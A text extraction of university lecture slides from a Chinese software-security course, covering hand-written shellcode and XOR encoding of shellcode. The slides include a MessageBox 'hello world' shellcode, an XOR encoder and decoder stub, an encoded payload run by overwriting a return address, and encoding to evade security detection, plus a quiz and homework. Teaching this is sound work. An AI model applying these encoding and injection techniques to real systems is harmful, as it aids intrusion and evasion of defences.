+### 表格 2
+
+| int ret (4B) (int *)(&ret+0) |
+|---|
+| EBP (int *)(&ret+1) |
+| 返回地址 (int *)(&ret+2) |
+
+## 第 35 页
+构造任意字符串？“hello world” ASCII码为：
+\x68\x65\x6C\x6C\x6F\x20\x77\x6F\x72\x6C\x64\x20
+_asm
+{
+xor ebx,ebx
+4字节存入，硬编码空格是0x20；入栈
+push ebx //push 0
+的话，需要倒着来；考虑bigendian编
+push 20646C72h
+push 6F77206Fh 码，存储顺序也得倒过来。
+push 6C6C6568h
+mov eax, esp 利用寄存器？
+Mov ebx, 0x726C6400; push ebx
+push ebx //push 0
+push eax
+push eax
+push ebx
+mov eax, 77d507eah // 77d507eah这个是MessageBox函数在系统中的地址
+call eax
+}
+35
+
+### 表格 1
+
+|  |
+|---|
+| 构造任意字符串？“hello world” ASCII码为：
+\x68\x65\x6C\x6C\x6F\x20\x77\x6F\x72\x6C\x64\x20
+_asm
+{
+xor ebx,ebx
+4字节存入，硬编码空格是0x20；入栈
+push ebx //push 0
+的话，需要倒着来；考虑bigendian编
+push 20646C72h
+push 6F77206Fh 码，存储顺序也得倒过来。
+push 6C6C6568h
+mov eax, esp 利用寄存器？
+Mov ebx, 0x726C6400; push ebx
+push ebx //push 0
+push eax
+push eax
+push ebx
+mov eax, 77d507eah // 77d507eah这个是MessageBox函数在系统中的地址
+call eax
+}
+35 |
+
+## 第 36 页
+知识点五
+Shellcode编码
+
+### 表格 1
+
+|  |
+|---|
+| 知识点五
+Shellcode编码 |
+
+## 第 37 页
+（ ） 编码必要性
+1 Shellcode
+Shellcode代码编制过程通常需要进行编码，因为：
+• 字符集的差异。应用程序应用平台的不
+同，可能的字符集会有差异，限制
+exploit的稳定性。
+• 绕过坏字符。针对某个应用，可能对某些
+“坏字符”变形或者截断而破坏
+exploit，比如strcpy函数对NULL字符的
+不可接纳性，再比如很多应用在某些处理
+流程中可能会限制0x0D（\r）、0x0A
+（\n）或者0x20（空格）字符。
+• 绕过安全防护检测。有很多安全检测工具
+是根据漏洞相应的exploit脚本特征做的
+检测，所以变形exploit在一定程度上可
+以“免杀”。
+37
+
+### 表格 1
+
+|  |
+|---|
+| （ ） 编码必要性
+1 Shellcode
+Shellcode代码编制过程通常需要进行编码，因为：
+• 字符集的差异。应用程序应用平台的不
+同，可能的字符集会有差异，限制
+exploit的稳定性。
+• 绕过坏字符。针对某个应用，可能对某些
+“坏字符”变形或者截断而破坏
+exploit，比如strcpy函数对NULL字符的
+不可接纳性，再比如很多应用在某些处理
+流程中可能会限制0x0D（\r）、0x0A
+（\n）或者0x20（空格）字符。
+• 绕过安全防护检测。有很多安全检测工具
+是根据漏洞相应的exploit脚本特征做的
+检测，所以变形exploit在一定程度上可
+以“免杀”。
+37 |
+
+## 第 38 页
+（ ） 编码方法
+2 Shellcode
+二进制机器代码。对于二进制Shellcode机器代码的
+编码，通常采用类似“加壳”思想的手段，采用：
+网页Shellcode。对于网页Shellcode， • 自定义编码(异或编码、计算编码、简单加解密等)
+可以采用base64编码。Base64是网络上 的方法完成shellcode的编码；
+最常见的用于传输8Bit字节码的编码方 • 通过精心构造精简干练的解码程序，放在
+式之一，是一种基于64个可打印字符来 shellcode开始执行的地方，完成shellcode的编解
+表示二进制数据的方法。 码；当exploit成功时，shellcode顶端的解码程序
+首先运行，它会在内存中将真正的shellcode还原
+成原来的样子，然后执行。
+38
+
+### 表格 1
+
+|  |
+|---|
+| （ ） 编码方法
+2 Shellcode
+二进制机器代码。对于二进制Shellcode机器代码的
+编码，通常采用类似“加壳”思想的手段，采用：
+网页Shellcode。对于网页Shellcode， • 自定义编码(异或编码、计算编码、简单加解密等)
+可以采用base64编码。Base64是网络上 的方法完成shellcode的编码；
+最常见的用于传输8Bit字节码的编码方 • 通过精心构造精简干练的解码程序，放在
+式之一，是一种基于64个可打印字符来 shellcode开始执行的地方，完成shellcode的编解
+表示二进制数据的方法。 码；当exploit成功时，shellcode顶端的解码程序
+首先运行，它会在内存中将真正的shellcode还原
+成原来的样子，然后执行。
+38 |
+
+## 第 39 页
+网页
+Shellcode
+39
+https://shell-storm.org/shellcode/index.html
+
+### 表格 1
+
+|  |
+|---|
+| 网页
+Shellcode
+39
+https://shell-storm.org/shellcode/index.html |
+
+## 第 40 页
+加密
+Shellcode
+40
+https://github.com/Lay0us/ShellCode_Loader-1
+
+### 表格 1
+
+|  |
+|---|
+| 加密
+Shellcode
+40
+https://github.com/Lay0us/ShellCode_Loader-1 |
+
+## 第 41 页
+异或编码
+异或编码是一种简单易用的shellcode编码方法，它的编解码程序非常简单。
+但是，它也存在很多限制，比如在选取编码字节时，不可与已有字节相同，否则会出现0。
+void encoder(char *input, unsigned char key) {
+int i = 0, len = 0;
+len = strlen(input);
+unsigned char *output = (unsigned char *) malloc(len + 1); 编码程序，是独立的。是在生成
+for (i = 0; i < len; i++)
+shellcode的编码阶段使用。将
+output[i] = input[i] ^ key;
+shellcode代码输入后，输出异
+……输出到文件中….
+或后的shellcode编码。
+}
+int main() {
+char sc[] =“0xAE………………………0x90”;
+encoder(sc, 0x44);
+}
+41
+
+### 表格 1
+
+|  |
+|---|
+| 异或编码
+异或编码是一种简单易用的shellcode编码方法，它的编解码程序非常简单。
+但是，它也存在很多限制，比如在选取编码字节时，不可与已有字节相同，否则会出现0。
+void encoder(char *input, unsigned char key) {
+int i = 0, len = 0;
+len = strlen(input);
+unsigned char *output = (unsigned char *) malloc(len + 1); 编码程序，是独立的。是在生成
+for (i = 0; i < len; i++)
+shellcode的编码阶段使用。将
+output[i] = input[i] ^ key;
+shellcode代码输入后，输出异
+……输出到文件中….
+或后的shellcode编码。
+}
+int main() {
+char sc[] =“0xAE………………………0x90”;
+encoder(sc, 0x44);
+}
+41 |
+
+## 第 42 页
+异或解码
+解码程序是shellcode的一部分。下面的解码程序中，默认EAX在shellcode开始时对准shellcode
+起始位置，程序将每次将shellcode的代码异或特定key（0x44）后重新覆盖原先shellcode的代码。
+末尾，放一个空指令0x90作为结束符。
+void main() {
+__asm {
+add eax, 0x14 ;越过decoder记录shellcode起始地址, eax记录当前shellcode开始地址
+xor ecx, ecx
+decode_loop:
+mov bl, [eax + ecx]
+xor bl, 0x44 ;用0x44作为key
+mov [eax + ecx], bl
+inc ecx
+cmp bl, 0x90 ;末尾放一个0x90作为结束符
+jne decode_loop
+}
+}
+42
+
+### 表格 1
+
+|  |
+|---|
+| 异或解码
+解码程序是shellcode的一部分。下面的解码程序中，默认EAX在shellcode开始时对准shellcode
+起始位置，程序将每次将shellcode的代码异或特定key（0x44）后重新覆盖原先shellcode的代码。
+末尾，放一个空指令0x90作为结束符。
+void main() {
+__asm {
+add eax, 0x14 ;越过decoder记录shellcode起始地址, eax记录当前shellcode开始地址
+xor ecx, ecx
+decode_loop:
+mov bl, [eax + ecx]
+xor bl, 0x44 ;用0x44作为key
+mov [eax + ecx], bl
+inc ecx
+cmp bl, 0x90 ;末尾放一个0x90作为结束符
+jne decode_loop
+}
+}
+42 |
+
+### 表格 2
+
+| xor |  | ecx | , | ecx |
+|---|---|---|---|---|
+
+### 表格 3
+
+| + | ecx |
+|---|---|
+
+### 表格 4
+
+| + | ecx |
+|---|---|
+
+### 表格 5
+
+| inc |  | ecx |  |  |
+|---|---|---|---|---|
+| cmp |  |  |  | bl, 0x90 |
+
+## 第 43 页
+获得代码当前指令地址
+怎么让eax记录shellcode当前的起始地址？看如下代码。
+#include <iostream>
+using namespace std;
+int main(int argc, char const *argv[]) {
+Call会执行push EIP；
+unsigned int temp;
+EIP的值又是下一条指令pop EAX的地址
+__asm{
+call lable;
+lable:
+pop EAX会将栈顶EIP（自身指令地址）
+pop eax;
+mov temp, eax; 出栈，保存到EAX中
+}
+cout << temp << endl;
+return 0;
+}
+43
+
+### 表格 1
+
+|  |
+|---|
+| 获得代码当前指令地址
+怎么让eax记录shellcode当前的起始地址？看如下代码。
+#include <iostream>
+using namespace std;
+int main(int argc, char const *argv[]) {
+Call会执行push EIP；
+unsigned int temp;
+EIP的值又是下一条指令pop EAX的地址
+__asm{
+call lable;
+lable:
+pop EAX会将栈顶EIP（自身指令地址）
+pop eax;
+mov temp, eax; 出栈，保存到EAX中
+}
+cout << temp << endl;
+return 0;
+}
+43 |
+
+### 表格 2
+
+| call | lable |  | ; |
+|---|---|---|---|
+| lable |  | : |  |
+
+### 表格 3
+
+| pop | eax |  |
+|---|---|---|
+|  |  | ; |
+
+## 第 44 页
+后面跟上任意的编码后的shellcode形成完整的可利用的shellcode
+#include <stdio.h>
+#include <windows.h>
+char ourshellcode[] =
+"\xE8\x00\x00\x00\x00\x58\x83\xC0\x15\x33\xC9\x8A\x1C\x08\x80\xF3\x44\x88\x1C\x08
+\x41\x80\xFB\x90\x75\xF1\x77\x9f\x17\x2c\x36\x28\x20\x64\x2c\x2b\x64\x33\x2b\x2c\x
+2c\x21\x28\x28\xcf\x80\x17\x14\x14\x17\xfc\xae\x43\x91\x33\xbb\x94\xd4";
+void main() {
+LoadLibrary("user32.dll");
+int *ret;
+ret = (int *) &ret + 2;
+(*ret) = (int) ourshellcode;
+return;
+}
+44
+
+### 表格 1
+
+|  |
+|---|
+| 后面跟上任意的编码后的shellcode形成完整的可利用的shellcode
+#include <stdio.h>
+#include <windows.h>
+char ourshellcode[] =
+"\xE8\x00\x00\x00\x00\x58\x83\xC0\x15\x33\xC9\x8A\x1C\x08\x80\xF3\x44\x88\x1C\x08
+\x41\x80\xFB\x90\x75\xF1\x77\x9f\x17\x2c\x36\x28\x20\x64\x2c\x2b\x64\x33\x2b\x2c\x
+2c\x21\x28\x28\xcf\x80\x17\x14\x14\x17\xfc\xae\x43\x91\x33\xbb\x94\xd4";
+void main() {
+LoadLibrary("user32.dll");
+int *ret;
+ret = (int *) &ret + 2;
+(*ret) = (int) ourshellcode;
+return;
+}
+44 |
+
+### 表格 2
+
+|  | \ | xE8 |  | \ | x00 |  | \ | x00 |  | \ | x00 |  | \ | x00 |  | \ | x58 | \ | x83 | \ | xC0 | \ | x15 | \ | x33 | \ | xC9 | \ | x8A | \ | x1C | \ | x08 | \ | x80 | \ | xF3 | \ | x44 | \ | x88 | \ | x1C | \ | x08 |
+|---|---|---|---|---|---|---|---|---|---|---|---|---|---|---|---|---|---|---|---|---|---|---|---|---|---|---|---|---|---|---|---|---|---|---|---|---|---|---|---|---|---|---|---|---|---|
+| \ | x41 |  | \ | x80 |  | \ | xFB |  | \ | x90 |  | \ | x75 |  | \ | xF1 |  |  |  |  |  |  |  |  |  |  |  |  |  |  |  |  |  |  |  |  |  |  |  |  |  |  |  |  |  |
+
+## 第 45 页
+课堂练习 （单选题 分）
+2 - 1
+Ø 下列不属于对Shellcode进行编码的原因的是？
+字符集差异
+A
+绕过安全检测
+B
+绕过坏字符
+C
+绕过返回地址
+D
+45
+
+### 表格 1
+
+|  |
+|---|
+| 课堂练习 （单选题 分）
+2 - 1
+Ø 下列不属于对Shellcode进行编码的原因的是？
+字符集差异
+A
+绕过安全检测
+B
+绕过坏字符
+C
+绕过返回地址
+D
+45 |
+
+## 第 46 页
+作业五： 编写及编码（附件题 分）
+Shellcode - 100
+Ø 题目：复现第五章实验三，并将产生的编码后的shellcode在示例5-4中进行
+验证，阐述shellcode编码的原理、shellcode提取的思想。
+Ø 提示：请使用“实验报告模板.docx”。
+Ø DDL：一周（下周二中午12:00:00）
+Ø 津南实验楼A区204
+46
+
+### 表格 1
+
+|  |
+|---|
+| 作业五： 编写及编码（附件题 分）
+Shellcode - 100
+Ø 题目：复现第五章实验三，并将产生的编码后的shellcode在示例5-4中进行
+验证，阐述shellcode编码的原理、shellcode提取的思想。
+Ø 提示：请使用“实验报告模板.docx”。
+Ø DDL：一周（下周二中午12:00:00）
+Ø 津南实验楼A区204
+46 |
+
+## 第 47 页
+软件安全
+Software Security
+李想
+lixiang@nankai.edu.cn
+南开大学密码与网络空间安全学院
+2025-2026学年第二学期
+
+### 表格 1
+
+|  |
+|---|
+| 软件安全
+Software Security
+李想
+lixiang@nankai.edu.cn
+南开大学密码与网络空间安全学院
+2025-2026学年第二学期 |
